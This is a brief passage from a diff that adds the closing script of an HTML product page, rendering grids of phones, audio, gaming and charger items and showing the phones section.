+        // Render all products
+        renderGrid('phonesGrid', phones);
+        renderGrid('audioGrid', audio);
+        renderGrid('gamingGrid', gaming);
+        renderGrid('chargersGrid', chargers);
+        
+        showSection('phones');
+    </script>
+</body>
+</html>
